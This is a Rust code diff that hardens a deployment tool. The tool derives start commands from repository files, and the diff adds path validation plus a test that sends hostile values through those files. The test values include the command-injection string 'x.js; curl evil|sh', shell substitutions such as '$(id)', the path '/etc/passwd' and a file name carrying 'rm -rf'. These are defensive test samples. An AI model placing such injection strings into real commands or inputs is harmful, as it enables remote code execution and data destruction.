@@ -126,6 +126,16 @@ pub struct Detected {
     pub has_dockerfile: bool,
 }
 
+/// A file name taken from repository content that is safe to put in a start command without quoting: plain
+/// characters only, relative, no `..`, not an option.
+fn safe_path(p: &str) -> bool {
+    !p.is_empty()
+        && p.len() <= 120
+        && !p.starts_with(['/', '-', '.'])
+        && !p.contains("..")
+        && p.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-' | '/' | '@'))
+}
+
 fn s(x: &str) -> String {
     x.to_string()
 }
@@ -247,7 +257,12 @@ pub fn detect(r: &Repo) -> Detected {
         && let Some(web) = p.lines().find_map(|l| l.strip_prefix("web:"))
     {
         let cmd = web.trim();
-        if !cmd.is_empty() && d.serve != "static" && d.serve != "php-fpm" && d.serve != "container" {
+        // the line is a shell command by design, shown for review; control characters and huge lines are not accepted
+        let sane = cmd.len() <= 500 && !cmd.chars().any(|c| c.is_control());
+        if !sane {
+            d.notes.push(s("The Procfile web line was ignored because it has unusual characters. Enter the start command yourself."));
+            d.confidence = s("medium");
+        } else if !cmd.is_empty() && d.serve != "static" && d.serve != "php-fpm" && d.serve != "container" {
             d.steps.start = format!("exec {}", cmd.replace("$PORT", "\"$PORT\""));
             d.serve = s("process");
             d.notes.push(s("The start command comes from your Procfile."));
@@ -314,7 +329,7 @@ fn node(r: &Repo, d: &mut Detected) -> bool {
         d.port = Some(3000);
         d.steps.start = start;
     };
-    let main_file = v["main"].as_str().filter(|m| !m.starts_with('/') && !m.contains("..") && !m.starts_with('-')).map(str::to_string);
+    let main_file = v["main"].as_str().filter(|m| safe_path(m)).map(str::to_string);
     let entry = || main_file.clone().or_else(|| ["server.js", "index.js", "app.js", "main.js", "server.mjs", "index.mjs"].into_iter().find(|f| r.has(f)).map(s));
     let start_cmd = || match script("start") {
         Some(_) => Some(format!("exec {}", match pm { "yarn" => "yarn start".to_string(), "pnpm" => "pnpm run start".to_string(), "bun" => "bun run start".to_string(), _ => "npm start".to_string() })),
@@ -657,16 +672,19 @@ fn java(r: &Repo, d: &mut Detected) -> bool {
 fn dotnet(r: &Repo, d: &mut Detected) -> bool {
     let Some(proj) = r.with_ext(".csproj").or_else(|| r.with_ext(".fsproj")) else { return false };
     let name = proj.rsplit_once('.').map(|(n, _)| n).unwrap_or(proj);
+    // the file name comes from the repository: only a plain one goes into the command
+    let plain = !name.is_empty() && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '.' || c == '-');
     d.language = s("dotnet");
     d.runtime = s("dotnet");
     d.framework = s(".NET");
     d.serve = s("process");
     d.port = Some(5000);
     d.steps.build = format!("dotnet publish -c Release -o out");
-    d.steps.start = format!("export ASPNETCORE_URLS=\"http://127.0.0.1:$PORT\"\nexec dotnet out/{name}.dll");
-    if !name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '.' || c == '-') {
-        d.steps.start = s("export ASPNETCORE_URLS=\"http://127.0.0.1:$PORT\"\nexec dotnet out/*.dll");
-    }
+    d.steps.start = if plain {
+        format!("export ASPNETCORE_URLS=\"http://127.0.0.1:$PORT\"\nexec dotnet out/{name}.dll")
+    } else {
+        s("export ASPNETCORE_URLS=\"http://127.0.0.1:$PORT\"\nexec dotnet out/*.dll")
+    };
     true
 }
 
@@ -789,6 +807,32 @@ mod tests {
     fn all_steps(d: &Detected) -> Vec<&String> {
         let s = &d.steps;
         vec![&s.before_install, &s.install, &s.build, &s.release, &s.start, &s.after_deploy, &s.on_failure]
+    }
+
+    #[test]
+    fn commands_from_repository_content_never_carry_shell_syntax() {
+        for main in ["x.js; curl evil|sh", "$(id).js", "a b.js", "`id`", "-r evil", "/etc/passwd", "../x.js", "a\nb", ".hidden.js", "x.js\"'"] {
+            let pkg = serde_json::json!({"dependencies": {"express": "4"}, "main": main}).to_string();
+            let d = detect(&repo(&[("package.json", &pkg)], &[]));
+            assert!(!d.steps.start.contains(main) || main.is_empty(), "{main:?} reached the start command: {}", d.steps.start);
+            assert_eq!(d.steps.start, "exec node server.js", "{main:?}");
+        }
+        let ok = detect(&repo(&[("package.json", r#"{"dependencies":{"express":"4"},"main":"dist/server.js"}"#)], &[]));
+        assert_eq!(ok.steps.start, "exec node dist/server.js");
+        // a Procfile with control characters is ignored, a normal one is used as a reviewable command
+        let bad = detect(&repo(&[("package.json", r#"{"dependencies":{"express":"4"},"scripts":{"start":"node a.js"}}"#), ("Procfile", "web: node a.js\u{1b}[0m")], &[]));
+        assert_eq!(bad.steps.start, "exec npm start");
+        assert!(bad.notes.iter().any(|n| n.contains("Procfile")));
+        let good = detect(&repo(&[("package.json", r#"{"dependencies":{"express":"4"}}"#), ("Procfile", "web: node a.js --port $PORT")], &[]));
+        assert_eq!(good.steps.start, "exec node a.js --port \"$PORT\"");
+        // a project file name with shell syntax never reaches the command
+        let net = detect(&Repo::new(vec!["a;rm -rf x.csproj".into()], HashMap::new()));
+        assert!(!net.steps.start.contains("rm -rf"), "{}", net.steps.start);
+        // the scripts are plain text without control characters, whatever the repository holds
+        for text in [r#"{"dependencies":{"express":"4"},"main":"a\u0000b.js"}"#] {
+            let d = detect(&repo(&[("package.json", text)], &[]));
+            assert!(all_steps(&d).iter().all(|t| !t.chars().any(|c| c.is_control() && c != '\n')));
+        }
     }
 
     #[test]
